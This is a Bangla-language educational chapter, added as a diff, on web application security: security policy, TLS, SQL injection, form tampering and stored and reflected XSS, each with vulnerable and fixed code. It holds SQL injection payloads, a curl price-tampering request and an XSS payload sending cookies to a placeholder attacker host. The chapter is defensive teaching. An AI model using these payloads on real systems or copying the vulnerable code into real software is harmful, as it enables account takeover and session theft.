@@ -1,0 +1,271 @@
+---
+title: ওয়েব অ্যাপ্লিকেশন সিকিউরিটি
+slug: web-application-security
+order: 8
+description: সিকিউরিটি পলিসি, SSL/TLS, আর অ্যাপ্লিকেশন-লেভেল থ্রেট — SQL Injection, ফর্ম ট্যাম্পারিং, আর Cross Site Scripting — প্রতিটার জন্য vulnerable-বনাম-fixed কোডসহ, যাতে পরীক্ষায় আসা মেকানিক্সগুলো কখনো বিমূর্ত না থাকে।
+objectives:
+  - একটা web application security policy আসলে কী নির্ধারণ করে আর কোনো কোড লেখার আগেই এটা কেন গুরুত্বপূর্ণ তা ব্যাখ্যা করতে পারা
+  - SSL/TLS handshake ধারণাগতভাবে বর্ণনা করতে পারা আর একটা certificate আসলে কী প্রমাণ করে তা ব্যাখ্যা করতে পারা
+  - Network-level security-কে Application-level security থেকে আলাদা করতে পারা
+  - কোডে একটা SQL Injection দুর্বলতা চিহ্নিত করে সেটাকে একটা parameterized query দিয়ে নিরাপদভাবে নতুন করে লিখতে পারা
+  - Client-side validation থাকা সত্ত্বেও server-side validation কেন বাধ্যতামূলক তা ব্যাখ্যা করতে পারা
+  - Stored আর Reflected Cross Site Scripting-এর পার্থক্য করতে পারা এবং প্রতিটার সমাধান বর্ণনা করতে পারা
+prerequisites:
+  - Server-Side Programming and Databases (relational data access)
+  - JSP, Servlet, PHP, and JDBC (PreparedStatement)
+tags: [security, security-policy, ssl, tls, https, network-level-security, application-level-security, sql-injection, prepared-statement, form-tampering, server-side-validation, xss, cross-site-scripting, owasp]
+sources:
+  - type: ai-generated
+    citation: Compiled from standard web-security references (OWASP conventions) following the NU syllabus outline
+  - type: official-syllabus
+    citation: NU MCSE Syllabus 2021–22, Course 610209
+  - type: ai-generated
+    citation: Bangla rewrite of the English source chapter, preserving identical technical content
+---
+
+এই বিষয়ের আগের প্রতিটা অধ্যায় এমন কিছু বানিয়েছে যা কাজ করে। এই অধ্যায়টা সেই সময়ের গল্প, যখন সেই জিনিসটা এমন কারো মুখোমুখি হয় যে সেটা ভেঙে ফেলতে চায়। Web Application Security হলো 610209 Syllabus-এর সবচেয়ে বেশি নম্বরের একটা টপিক: একটা কাজ-করা CRUD Application আর একটা "Production-Ready" Application এক জিনিস না, আর এই ফাঁকটা প্রায় পুরোপুরিই Security-র — Transport Layer-এ SSL/TLS, আর Application Layer-এ SQL Injection, Form Tampering, আর Cross Site Scripting। প্রতিটার একটা নির্দিষ্ট, মুখস্থ-করার-মতো vulnerable-code-বনাম-fixed-code প্যাটার্ন আছে, আর ঠিক এভাবেই এই টপিক পরীক্ষায় আসে।
+
+## সহজ ভাষায়
+
+ওয়েবে Security দুইটা একদম আলাদা জায়গায় ঘটে, আর এই দুইটা গুলিয়ে ফেলাই সবচেয়ে সাধারণ পরীক্ষার ভুল। **Network-Level Security** (SSL/TLS, HTTPS) ডেটাকে সুরক্ষা দেয় *যাওয়ার পথে* — Browser আর Server-এর মাঝখানে। ভাবো একটা সাঁজোয়া কুরিয়ার ভ্যানের মতো: রাস্তায় কেউ ভেতরে কী আছে তা পড়তে বা বদলাতে পারবে না। **Application-Level Security** *অ্যাপ্লিকেশনটাকেই* সুরক্ষা দেয় সেই ডেটা থেকে, যা এটা পায় — সাঁজোয়া ভ্যান নিরাপদে একটা প্যাকেজ পৌঁছে দিলেও, অফিসকে তবু চেক করতে হয় প্যাকেজের ভেতরে বোমা আছে কিনা, খোলার আগে। SQL Injection, Form Tampering, আর XSS — এই সবকিছুই "প্যাকেজের ভেতরে বোমা" সমস্যা: সংযোগটা পুরোপুরি নিরাপদ ছিল, কিন্তু অ্যাপ্লিকেশন ভেতরের জিনিসটাকে অন্ধভাবে বিশ্বাস করে ফেলেছিল। <Bn>নেটওয়ার্ক-লেভেল সিকিউরিটি (SSL/TLS) ডেটা পরিবহনের সময় সুরক্ষা দেয় — কেউ মাঝপথে দেখতে বা বদলাতে পারে না। অ্যাপ্লিকেশন-লেভেল সিকিউরিটি হলো সার্ভার যে ডেটা পায়, সেটাকে বিশ্বাস না করে যাচাই করা — নিরাপদ পরিবহনের পরও ভেতরের ডেটা ক্ষতিকর হতে পারে।</Bn> এই অধ্যায়ের প্রতিটা টেকনিক এই দুইটা শিরোনামের একটার নিচেই পড়ে, আর প্রতিটা অ্যাপ্লিকেশনের দুইটাই দরকার — একটা ছাড়া আরেকটা অর্ধেক-বানানো একটা তালার মতো।
+
+## Web Application Security Policy
+
+Security-র কোনো কোড লেখার আগে, একটা পরিণত প্রতিষ্ঠান একটা **Security Policy** লেখে — একটা ডকুমেন্ট, কোড না — যেখানে সহজ ভাষায় বলা থাকে সিস্টেম আর যারা এটা বানায় ও ব্যবহার করে তাদের কাছে কী প্রত্যাশা করা হয়। একটা Policy সাধারণত অন্তত এই বিষয়গুলো কভার করে:
+
+- **Acceptable Use** — সিস্টেমটা কী কাজে ব্যবহার করা যাবে, আর স্পষ্টভাবে কী কাজে যাবে না (যেমন, লগইন Credential কারো সাথে শেয়ার করা যাবে না)।
+- **Data Handling** — কোন ডেটা Sensitive (পাসওয়ার্ড, পেমেন্ট ডিটেইলস, ব্যক্তিগত তথ্য), সেটা কীভাবে সংরক্ষণ করতে হবে, আর কে সেটা অ্যাক্সেস করতে পারবে।
+- **Incident Response** — কিছু ভুল হয়ে গেলে *কখন*, *যদি* না — কী পদক্ষেপ নেওয়া হবে: কাকে জানানো হবে, কত দ্রুত, আর ক্ষতিগ্রস্ত User-দের কীভাবে জানানো হবে।
+
+একটা Policy নিজে কোনো Technical Control না — একটা Firewall Rule স্বয়ংক্রিয়ভাবে কিছু প্রয়োগ করে, আর একটা Policy হলো মানুষের একটা সমঝোতা, যা পূরণ করার জন্য Technical Control বানানো হয়। Policy উত্তর দেয় "কী সত্যি হতে হবে"; এই অধ্যায়ের বাকি অংশ উত্তর দেয় "সেটা আমরা কীভাবে সত্যি বানাই।"
+
+<Callout variant="note" title="পাসওয়ার্ড Data Handling-এর অংশ, Network Security-র নয়">
+পাসওয়ার্ড কখনো Plaintext-এ সংরক্ষণ করা উচিত না, আর শুধু সাধারণ Hashing-ও যথেষ্ট না — একটা আধুনিক Password-Hashing Algorithm (bcrypt, scrypt, বা Argon2) প্রতি-User একটা Salt সহ হলো গৃহীত মানদণ্ড। এটাকে Network-Level টপিক ভাবা সহজ একটা ভুল, কিন্তু এটা পুরোপুরিই এই বিষয়ে যে অ্যাপ্লিকেশন ইতিমধ্যে HTTPS-এ নিরাপদে পাওয়া ডেটা কীভাবে সংরক্ষণ করে।
+</Callout>
+
+## Network-Level Security: SSL আর TLS
+
+<Definition term="SSL/TLS">SSL (Secure Sockets Layer) আর এর আধুনিক উত্তরসূরি TLS (Transport Layer Security) হলো Cryptographic Protocol যা একটা Client আর একটা Server-এর মধ্যে চলাচলরত ডেটা সুরক্ষিত করে, Confidentiality (মাঝখানে কেউ এটা পড়তে পারে না), Integrity (কেউ চুপিসারে এটা বদলাতে পারে না), আর Server Authentication (Client যাচাই করতে পারে যে এটা সত্যিই উদ্দিষ্ট Server-এর সাথে কথা বলছে) নিশ্চিত করে। "SSL" এখনো অনানুষ্ঠানিকভাবে ব্যবহার হয়, যদিও আধুনিক Browser আসলে TLS Negotiate করে।</Definition>
+
+HTTPS আসলে সাধারণ TCP সংযোগের বদলে একটা TLS সংযোগের উপর দিয়ে বহন করা HTTP। কোনো HTTP Request বা Response আদান-প্রদানের আগে, Browser আর Server একটা **Handshake** সম্পন্ন করে — একটা ছোট Negotiation যা একটা Shared Secret Key তৈরি করে, যা দুজনের কারোরই আগে ছিল না, আর সেই Key কখনোই Network-এর মধ্য দিয়ে খোলাভাবে পাঠানো হয় না।
+
+<Mermaid caption="A simplified TLS handshake — negotiation and certificate verification happen once, then every subsequent message is encrypted with a session key both sides derived independently." chart={`sequenceDiagram
+    participant C as Browser (Client)
+    participant S as Web Server
+    C->>S: ClientHello (TLS versions supported, cipher suites, random number)
+    S->>C: ServerHello + Certificate (server's public key, issued by a trusted CA)
+    Note over C: Browser checks the certificate against its trusted CA list and the site's domain name
+    C->>S: Key exchange (a secret derived so both sides can compute the same session key)
+    Note over C,S: Both sides now hold an identical symmetric session key
+    C->>S: Encrypted HTTP request
+    S->>C: Encrypted HTTP response`} />
+
+প্রতিটা ধাপ কী অর্জন করে:
+
+1. **ClientHello** — Browser ঘোষণা করে কোন কোন TLS Version আর Cipher Suite (Encryption Algorithm) এটা সাপোর্ট করে, সাথে একটা Random Number যা পরে Key তৈরিতে ব্যবহৃত হবে।
+2. **ServerHello + Certificate** — Server একটা Cipher Suite বেছে নেয় আর তার **Digital Certificate** পাঠায়, যাতে থাকে তার Public Key, আর যা Sign করা একটা Certificate Authority (CA) দিয়ে, যাকে Browser আগে থেকেই বিশ্বাস করে। Certificate একটা দাবি — "আমি `example.com`, আর একটা বিশ্বস্ত তৃতীয় পক্ষ এর সাক্ষ্য দিচ্ছে" — এটা প্রমাণ করে *পরিচয়*, সাইটের কন্টেন্টের *বিশ্বাসযোগ্যতা* না।
+3. **Key Exchange** — Browser আর Server Asymmetric Cryptography (Server-এর Public/Private Key Pair) ব্যবহার করে একটা Symmetric Session Key-তে একমত হয়, সেই Key কখনো Network-এর মধ্য দিয়ে না পাঠিয়েই।
+4. **Encrypted Communication** — এখান থেকে, প্রতিটা HTTP Request আর Response দ্রুত Symmetric Session Key দিয়ে Encrypt হয়; Asymmetric Cryptography শুধু Handshake-এর সময় সংক্ষিপ্তভাবে ব্যবহার হয়, কারণ এটা গণনাগতভাবে ব্যয়বহুল।
+
+এই কারণেই Padlock আইকন গুরুত্বপূর্ণ: এর মানে হলো পাতাটা এমন একটা চ্যানেলের মধ্য দিয়ে এসেছে, যেখানে আড়িপাতা আর টেম্পারিং গণনাগতভাবে অসম্ভব, আর Certificate-এর Domain সেই Domain-এর সাথে মিলে যেটাতে Browser সংযুক্ত হয়েছিল। এটা *সাইটটা নিজে* বিশ্বাসযোগ্য কিনা বা এই অধ্যায়ের বাকি অংশে বর্ণিত Application-Level বাগ থেকে মুক্ত কিনা, সে ব্যাপারে কিছু বলে না — একটা Phishing সাইটও নিজের প্রতারণামূলক Domain-এর জন্য একদম বৈধ একটা Certificate রাখতে পারে। <Bn>প্যাডলক আইকনের অর্থ হলো ডেটা ট্রান্সপোর্টের সময় নিরাপদ ও এনক্রিপ্টেড — এর মানে এই না যে সাইটটি নিজেই বিশ্বাসযোগ্য।</Bn>
+
+## Application-Level Security
+
+Network-Level Security উত্তর দেয় "যাওয়ার পথে কেউ কি এই ডেটা পড়তে বা বদলাতে পারবে?" **Application-Level Security** সম্পূর্ণ ভিন্ন একটা প্রশ্নের উত্তর দেয়: "এই অ্যাপ্লিকেশন যে Input পায় — আর যে Output তৈরি করে — সেটা কি নিরাপদভাবে সামলায়?" একটা সাইট সম্পূর্ণভাবে HTTPS-এর উপর চলতে পারে, তারপরও একটা মাত্র Unescaped Form Field দিয়েই সহজে ভেঙে যেতে পারে, কারণ TLS শুধু পাইপটাকে সুরক্ষা দেয়, তার মধ্য দিয়ে কী বইছে সেটা না।
+
+এই অধ্যায়ের বাকি প্রতিটা Vulnerability-র একই মূল কারণ: অ্যাপ্লিকেশন এমন ডেটাকে বিশ্বাস করেছে, যাকে শত্রু হিসেবে গণ্য করা উচিত ছিল। সেই ডেটা একটা Form Field, একটা URL Parameter, একটা Cookie, বা একটা HTTP Header থেকে আসতে পারে — Server-এর নিজের বিশ্বস্ত কোড ছাড়া বাইরের যেকোনো কিছুই, সংজ্ঞা অনুযায়ী, Untrusted Input, যতক্ষণ না এটা যেখানে ব্যবহার হবে সেই জায়গার জন্য Validate, Escape, বা Parameterize করা হয়।
+
+## SQL Injection
+
+<Definition term="SQL Injection">SQL Injection হলো এমন একটা Vulnerability, যেখানে একজন Attacker এমন Input দেন যা সরাসরি একটা SQL Query String-এর সাথে জোড়া লাগিয়ে দেওয়া হয়, যার ফলে Database Developer-এর উদ্দেশ্য করা Query-র বদলে, বা তার সাথে, Attacker-নিয়ন্ত্রিত SQL চালিয়ে ফেলে। এটা সম্ভব হয় যখনই User Input একটা Separated Parameter হিসেবে না গিয়ে, Raw Text হিসেবে একটা Query-তে পৌঁছায়।</Definition>
+
+### একটা Vulnerable Query
+
+Form Input থেকে সরাসরি SQL String বানিয়ে লেখা একটা Login Check-এর কথা ভাবো, ঠিক যেভাবে এটা [JSP, Servlet, PHP, and JDBC](/bn/subject/610209/jsp-servlet-php-and-jdbc/)-এ বানানো একটা Login Form-এর পেছনের একটা Servlet-এ দেখা যেতে পারে:
+
+```java filename="LoginDao-vulnerable.java"
+String username = request.getParameter("username");
+String password = request.getParameter("password");
+
+String query = "SELECT * FROM users WHERE username = '" + username +
+               "' AND password = '" + password + "'";
+
+Statement stmt = connection.createStatement();
+ResultSet rs = stmt.executeQuery(query);
+if (rs.next()) {
+    // treat as a successful login
+}
+```
+
+এই কোড প্রতিটা সৎ User-এর জন্য নিখুঁতভাবে কাজ করে। সমস্যা হলো `username` আর `password` Raw Text হিসেবে Query-তে সেলাই করা হয়েছে, তাই Attacker যা টাইপ করেন তাই Database চালানো SQL-এর অংশ হয়ে যায় — Query String আর Data আসলে কখনো আলাদা করা হয় না।
+
+### একটা Injection Payload-এর গঠন
+
+ধরো একজন Attacker **username** ফিল্ডে নিচেরটা টাইপ করেন, password ফিল্ড খালি বা যেকোনো কিছু রেখে:
+
+```text
+admin'--
+```
+
+জোড়া লাগানো Query হয়ে যায়:
+
+```sql
+SELECT * FROM users WHERE username = 'admin'--' AND password = ''
+```
+
+বেশিরভাগ SQL Dialect-এ, `--` একটা Line Comment শুরু করে, তাই `--` থেকে লাইনের শেষ পর্যন্ত সবকিছু Database বাদ দিয়ে দেয়। Database আসলে যে Query চালায় সেটা হলো:
+
+```sql
+SELECT * FROM users WHERE username = 'admin'
+```
+
+এটা `admin` Row ফেরত দেয়, যে Password-ই দেওয়া হোক না কেন — Attacker কখনো Password না জেনেই `admin` হিসেবে Login করে ফেলেন। দ্বিতীয় একটা Classic Payload, `' OR '1'='1`, ভিন্নভাবে একই ফল অর্জন করে: এটা `WHERE` Clause-কে সবসময় True বানিয়ে দেয়, তাই Query পুরো `users` Table ফেরত দেয় আর অ্যাপ্লিকেশন Attacker-কে যে Row প্রথমে পড়ে সেটা হিসেবে Login করিয়ে দেয়।
+
+### নিরাপদ পুনর্লিখন: Parameterized Query
+
+সমাধান "Quote Escape করা" না — Attacker-রা Ad-Hoc Escaping পাশ কাটানোর উপায় খুঁজে পায় — সমাধান হলো User Input-কে কখনোই SQL Text-এর অংশ হতে না দেওয়া। একটা `PreparedStatement`, [Server-Side Programming and Databases](/bn/subject/610209/server-side-programming-and-databases/)-এ পরিচয় করানো হয়েছে আর JDBC অধ্যায় জুড়ে ব্যবহৃত হয়েছে, Query-র গঠন আর Parameter-এর মান Database-এ দুইটা আলাদা জিনিস হিসেবে পাঠায়:
+
+```java filename="LoginDao-safe.java"
+String username = request.getParameter("username");
+String password = request.getParameter("password");
+
+String query = "SELECT * FROM users WHERE username = ? AND password = ?";
+
+PreparedStatement stmt = connection.prepareStatement(query);
+stmt.setString(1, username);
+stmt.setString(2, password);
+
+ResultSet rs = stmt.executeQuery();
+if (rs.next()) {
+    // treat as a successful login
+}
+```
+
+<Definition term="PreparedStatement (Security Context)">একটা PreparedStatement হলো একটা Precompiled SQL Statement, যাতে Parameter-এর মানের জন্য Placeholder (`?`) থাকে। Driver Query-র গঠন একবার আর মানগুলো আলাদাভাবে পাঠায়, তাই `admin'--`-এর মতো একটা মান সবসময় username Column-এর সাথে তুলনা করার জন্য একটা Literal String হিসেবে গণ্য হয় — কখনো SQL Syntax হিসেবে না — যা Developer প্রতিটা বিপজ্জনক Character সঠিকভাবে Escape করছেন কিনা তার উপর নির্ভর না করে, Mechanism-এর স্তরেই Injection দূর করে দেয়।</Definition>
+
+একই Payload দিয়ে, Parameterized সংস্করণ শুধু এমন একটা Row খোঁজে যেখানে username Column আক্ষরিক অর্থে `admin'--` স্ট্রিং-এর সমান, কোনোটাই পায় না, আর Login ব্যর্থ হয়। `PreparedStatement` শুধু একটা JDBC সুবিধা না — এটা OWASP Top 10-এ বছরের পর বছর সবচেয়ে সাধারণ Vulnerability-র বিরুদ্ধে প্রধান প্রতিরক্ষা।
+
+## Form Modification আর Tampering
+
+Client-Side Validation — HTML-এর `required` Attribute, JavaScript Check, `maxlength`, সীমাবদ্ধ Dropdown তালিকা — তাৎক্ষণিক Feedback দিয়ে User Experience উন্নত করে, কিন্তু **শূন্য Security** দেয়, কারণ এটা সম্পূর্ণভাবে Browser-এর ভেতরেই চলে, যা User পুরোপুরি নিয়ন্ত্রণ করেন। একজন User Developer Tools খুলে একটা Hidden Field Edit করতে পারেন, অথবা — আরও সহজভাবে — Browser পুরোপুরি এড়িয়ে গিয়ে `curl`-এর মতো একটা টুল দিয়ে সরাসরি একটা Raw HTTP Request পাঠাতে পারেন:
+
+```bash
+curl -X POST https://shop.example.com/checkout \
+  -d "productId=42&quantity=1&price=0.01"
+```
+
+Server যদি `productId=42`-এর আসল দাম নিজের Database-এ খুঁজে দেখার বদলে `price` Field-কে বিশ্বাস করে, তাহলে Attacker মাত্র এক সেন্টে একটা পূর্ণ-দামের Product কিনে ফেলেছেন — কোনো Browser বা Form-এর দরকারই হয়নি। Client-Side Form কখনোই একটা Security Boundary ছিল না; এটা শুধু একটা সুবিধার Layer ছিল, আর `curl`-এর ভদ্র আচরণ করার কোনো বাধ্যবাধকতা নেই।
+
+<Definition term="Server-Side Validation">Server-Side Validation হলো প্রতিটা আসা মানকে Server-এ আবার পরীক্ষা করা, যেকোনো Client-Side Check থেকে স্বাধীনভাবে, কারণ Server-ই একমাত্র জায়গা যা অ্যাপ্লিকেশন পুরোপুরি নিয়ন্ত্রণ করে — যার মধ্যে আছে Client-এর দেওয়া কোনো দাম, Permission Level, বা Identifier কখনো বিশ্বাস না করা, যখন Server নিজেই সেই Authoritative মান খুঁজে বের করতে পারে।</Definition>
+
+Checkout উদাহরণের সমাধান: Controller নিজেই Product Table থেকে `productId=42`-এর দাম খুঁজে বের করে আর Client যা-ই দাম পাঠাক না কেন সেটা উপেক্ষা করে। সাধারণ নিয়ম: **Client-Side Validation User Experience-এর জন্য; Server-Side Validation Security-র জন্য**, আর টাকা, Permission, বা Ownership প্রভাবিত করে এমন প্রতিটা Field Server-এ আবার পরীক্ষা করতেই হবে।
+
+## Cross Site Scripting (XSS)
+
+<Definition term="Cross-Site Scripting (XSS)">Cross Site Scripting হলো এমন একটা Vulnerability, যেখানে একজন Attacker অন্য একজন User-এর Browser-এ, বিশ্বস্ত সাইটের Security Context-এর মধ্যেই, Malicious Script (সাধারণত JavaScript) চালিয়ে ফেলেন। এটা ঘটে যখন একটা অ্যাপ্লিকেশন সঠিকভাবে Encode না করেই একটা HTML Response-এ Untrusted Input লিখে দেয়, ফলে Browser Attacker-এর Script আর সাইটের পাঠাতে-চাওয়া কন্টেন্টের মধ্যে পার্থক্য করতে পারে না।</Definition>
+
+XSS গুরুত্বপূর্ণ কারণ একজন ভুক্তভোগীর ইতিমধ্যে Login করা Browser-এর ভেতরে চলা একটা Script Cookie পড়তে পারে, ভুক্তভোগী হিসেবে Request পাঠাতে পারে, বা স্ক্রিনে থাকা যেকোনো কিছু চুপিসারে বের করে নিতে পারে — এটা "পাতা ভুল দেখাচ্ছে" ধরনের বাগ না, এটা একটা সম্পূর্ণ Session-Hijacking আর Data-Theft প্রাইমিটিভ।
+
+### Stored XSS
+
+ধরো একটা Product Page-এর Comment Box User যা টাইপ করেন তা সংরক্ষণ করে আর পরে প্রতিটা Visitor-কে সেটা ফেরত দেখায়:
+
+```php filename="comment-vulnerable.php"
+// Saving the comment (simplified)
+$comment = $_POST['comment'];
+saveCommentToDatabase($productId, $comment);
+
+// Rendering comments for every visitor
+foreach (getCommentsForProduct($productId) as $c) {
+    echo "<div class='comment'>" . $c . "</div>";
+}
+```
+
+যদি একজন Attacker `<script>document.location='https://evil.example/steal?c=' + document.cookie</script>` ধারণকারী একটা Comment জমা দেন, সেই String ঠিক যেমন আছে তেমনই সংরক্ষিত হয়ে যায়। পরে যে-ই Visitor পাতাটা Load করেন, তাদের Browser-এ চুপিসারে সেই Script চলে যায় — এটাই **Stored XSS**: Payload অ্যাপ্লিকেশনের নিজের Data-তে স্থায়ীভাবে থেকে যায়, শুধু Attacker-কে না, ভবিষ্যতের প্রতিটা Viewer-কে আক্রমণ করে।
+
+### Reflected XSS
+
+একটা Search Page, যা Search Term ফলাফল পাতায় ফেরত দেখায়, একটা Classic Reflected উদাহরণ:
+
+```php filename="search-vulnerable.php"
+$term = $_GET['q'];
+echo "<p>Search results for: " . $term . "</p>";
+```
+
+এখানে কিছুই সংরক্ষিত হয় না — Payload নিজেই URL-এ থাকে, যেমন `search.php?q=<script>...</script>`, আর Attacker-কে একজন নির্দিষ্ট ভুক্তভোগীকে সেই সাজানো Link-এ ক্লিক করানোর ফাঁদে ফেলতেই হয়। Script শুধু তাদের জন্যই চলে যারা Link অনুসরণ করেন, আর এ কারণেই একে **Reflected** বলা হয়: Server একই Response-এ সরাসরি Payload "প্রতিফলিত" করে দেয়, কোনো Database জড়িত না থাকে।
+
+| দিক | Stored XSS | Reflected XSS |
+|---|---|---|
+| Payload কোথায় থাকে | অ্যাপ্লিকেশনের Database-এ সংরক্ষিত | শুধু Request URL বা Form Submission-এ |
+| কারা প্রভাবিত হয় | আক্রান্ত পাতা দেখা প্রতিটা Visitor | শুধু যিনি সাজানো Link-এ ক্লিক করেন |
+| Attacker-এর পরিশ্রম | একটা Submission, অনির্দিষ্টকাল টিকে থাকে | একজন ভুক্তভোগীকে Link-এ ক্লিক করানোর জন্য Social-Engineer করতেই হয় |
+| সাধারণ উৎস | Comment, Review, Profile Field, Forum Post | Search Box, Input ফেরত দেখানো Error Message |
+
+### সমাধান: Output Encoding
+
+দুই ক্ষেত্রেই Vulnerability একই: User-নিয়ন্ত্রিত Text HTML-এ লেখা হয়, Browser-কে না বলেই যে "একে Plain Text হিসেবে ধরো, Markup না।" সমাধান হলো **Output Encoding** (Escaping) — HTML-Special Character (`<`, `>`, `&`, `"`, `'`)-কে ক্ষতিহীন Entity সমতুল্যে রূপান্তর করা, ঠিক পাতায় লেখার আগমুহূর্তে:
+
+```php filename="comment-safe.php"
+foreach (getCommentsForProduct($productId) as $c) {
+    echo "<div class='comment'>" . htmlspecialchars($c, ENT_QUOTES, 'UTF-8') . "</div>";
+}
+```
+
+Encoding প্রয়োগ করার পর, সংরক্ষিত Payload `<script>...</script>` আক্ষরিক, নিষ্ক্রিয় Text `&lt;script&gt;...&lt;/script&gt;` হিসেবে Render হয় — Text হিসেবে দেখা যায়, কখনো Code হিসেবে চলে না। একই সমাধান Search উদাহরণেও প্রযোজ্য: `$term`-কে HTML-এ লেখার মুহূর্তে Encode করো, Request থেকে পড়ার মুহূর্তে না, কারণ একটা মানের হয়তো প্রথমে অন্য কাজের জন্য (যেমন একটা Database Lookup) নিজের Raw রূপ সত্যিকারভাবে দরকার হতে পারে।
+
+<Callout variant="warning" title="Input-এর জায়গায় না, Output-এর জায়গায় Encode করো">
+একটা সাধারণ ভুল হলো Input পাওয়ার সাথে সাথে একবার "Sanitize" করা আর ধরে নেওয়া যে এটা সব জায়গায় নিরাপদ। Data-কে সেই নির্দিষ্ট Context-এর জন্য Encode করো, যেখানে এটা ঢুকতে যাচ্ছে — HTML Body, HTML Attribute, URL, বা JavaScript String-এর নিয়ম আলাদা আলাদা — যতটা সম্ভব সেই জায়গার কাছাকাছি, যেখানে মানটা আসলে লেখা হচ্ছে।
+</Callout>
+
+## বাস্তব উদাহরণ
+
+একটা ছোট বাংলাদেশি অনলাইন বইয়ের দোকানের Review Section Reviewer-এর Text সরাসরি Product Page-এর HTML-এ সংরক্ষণ করত। একটা নিয়মিত Security Check-এর সময়, একজন Tester একটা Review হিসেবে `<script>alert(document.cookie)</script>` জমা দেন, আর ঠিক পরের Visitor-এর Browser-এ তার নিজের Session Cookie Pop-Up হয়ে ওঠে — Stored XSS-এর প্রমাণ, কারণ Script সংরক্ষিত হয়ে গিয়েছিল আর এখন প্রতিটা Visitor-এর জন্য চলছিল। আলাদাভাবে, একই সাইটের Login Form-এ username Field-এ Classic `' OR '1'='1` Payload-এ Vulnerable পাওয়া যায়, কারণ Login Query String Concatenation দিয়ে বানানো হয়েছিল। দুইটাই একই সপ্তাহে ঠিক করা হয়: Query একটা `PreparedStatement` দিয়ে নতুন করে লেখা হয়, আর যেখানেই User Text HTML-এ Render হতো, সেটা আগে `htmlspecialchars()`-এর মধ্য দিয়ে পাঠানো হয়। সাইটটা ইতিমধ্যে পুরোপুরি HTTPS-এর উপর চলছিল — এই অধ্যায়ের মূল কথাটাই এখানে: Network-Level Security কখনো দুর্বল দিকটা ছিলই না।
+
+## মূল বিষয়গুলো
+
+<KeyPoints>
+- Network-Level Security (SSL/TLS/HTTPS) যাওয়ার পথে ডেটা সুরক্ষিত করে; Application-Level Security অ্যাপকে সে যে ডেটা পায় তা থেকে সুরক্ষিত করে — দুটোই দরকার।
+- TLS Handshake: ClientHello → ServerHello + Certificate → Key Exchange → একটা Shared Symmetric Session Key দিয়ে Encrypted Communication।
+- একটা Certificate পরিচয় প্রমাণ করে (একটা বিশ্বস্ত CA-র সাক্ষ্যে) — সাইটের Content বা Intention বিশ্বাসযোগ্য কিনা তা প্রমাণ করে না।
+- একটা Security Policy Organization-এর স্তরে Acceptable Use, Data Handling আর Incident Response নির্ধারণ করে, কোনো Technical Control লেখার আগেই।
+- SQL Injection: User Input SQL Text-এ জোড়া লাগানো; `?` Placeholder-সহ একটা `PreparedStatement` Query-র গঠনকে Data থেকে আলাদা রাখে আর গঠনগতভাবেই এটা দূর করে।
+- Classic Payload: `admin'--` (বাকি Query-কে Comment করে দেয়) আর `' OR '1'='1` (WHERE Clause-কে সবসময় True বানিয়ে দেয়)।
+- Client-Side Validation শুধু UX-এর জন্য — একজন User `curl`-এর মতো একটা টুল দিয়ে Browser এড়িয়ে যেতে পারেন, তাই প্রতিটা Security-সম্পর্কিত Check Server-এ আবার হতেই হবে।
+- Stored XSS অ্যাপের নিজের Data-তে টিকে থাকে আর ভবিষ্যতের প্রতিটা Viewer-কে আঘাত করে; Reflected XSS একটা মাত্র সাজানো URL-এ থাকে আর একজন ভুক্তভোগীর ক্লিক দরকার।
+- XSS-এর সমাধান হলো Output Encoding (যেমন `htmlspecialchars()`), যা Data HTML-এ লেখার মুহূর্তে প্রয়োগ করা হয়, শুধু প্রথম পাওয়ার সময় না।
+</KeyPoints>
+
+## সাধারণ ভুল
+
+<CommonMistakes>
+- HTTPS/SSL-কে নিজে থেকেই যথেষ্ট Security বলে বর্ণনা করা — Application-Level বাগ (SQLi, XSS) Transport Encrypted কিনা তাতে প্রভাবিত হয় না।
+- একটা Security Policy (প্রত্যাশা নির্ধারণকারী একটা Document)-কে একটা Technical Control (স্বয়ংক্রিয়ভাবে কিছু প্রয়োগ করা কোড)-এর সাথে গুলিয়ে ফেলা।
+- একটা `PreparedStatement`-এ পরিবর্তনের বদলে হাতে Quote Escape করে SQL Injection "ঠিক" করা — হাতে Escaping ভঙ্গুর আর পাশ কাটানো যায়।
+- Client-এর জমা দেওয়া একটা দাম, Role, বা Identifier বিশ্বাস করা, Server নিজের Data থেকে সেটা আবার বের না করে।
+- Client-Side JavaScript Validation-কে একটা Security ব্যবস্থা মনে করা — DOM Edit করে বা সরাসরি Request পাঠিয়ে এটা সবসময় পাশ কাটানো যায়।
+- Stored আর Reflected XSS গুলিয়ে ফেলা — Stored Database-এ থাকে আর প্রতিটা Visitor-কে আঘাত করে, Reflected একটা URL-এ থাকে আর একজন ভুক্তভোগীর Link-ক্লিক দরকার।
+- শুধু পাওয়ার সময় Input Encode করা, HTML-এ লেখার মুহূর্তে Output Encode না করে।
+</CommonMistakes>
+
+## দ্রুত রিভিশন
+
+<RevisionBox>
+- SSL/TLS Handshake: ClientHello → ServerHello + Certificate → Key Exchange → Encrypted Communication। Certificate পরিচয় প্রমাণ করে, বিশ্বাসযোগ্যতা না।
+- Network-Level Security = যাওয়ার পথে ডেটা সুরক্ষিত করে। Application-Level Security = অ্যাপ যে Input/Output সামলায় তা থেকে অ্যাপকে সুরক্ষিত করে।
+- Security Policy = Acceptable Use + Data Handling + Incident Response, Organization-এর স্তরে।
+- SQL Injection: `PreparedStatement` (`?` Placeholder) দিয়ে সমাধান করো, কখনো String Concatenation না। Payload: `admin'--`, `' OR '1'='1`।
+- Client-Side Validation = শুধু UX। Server-Side Validation = বাধ্যতামূলক Security; Client-এর দেওয়া দাম/Role/ID কখনো বিশ্বাস করো না।
+- XSS: Stored = DB-তে সংরক্ষিত, সবাইকে আঘাত করে; Reflected = URL-এ, যে ক্লিক করে তাকে আঘাত করে। সমাধান = Display-এর মুহূর্তে Output Encoding (`htmlspecialchars()` বা সমতুল্য)।
+</RevisionBox>
+
+## পরীক্ষার প্রস্তুতি
+
+<ExamTip>
